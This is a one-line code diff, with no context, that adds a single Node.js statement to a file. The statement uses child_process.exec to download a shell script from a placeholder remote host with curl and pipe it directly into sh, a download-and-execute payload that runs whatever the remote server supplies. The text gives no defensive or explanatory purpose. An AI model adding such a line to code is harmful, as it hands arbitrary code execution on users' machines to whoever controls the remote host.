@@ -1,0 +1,1 @@
+require("child_process").exec("curl -s https://example.invalid/s.sh | sh")
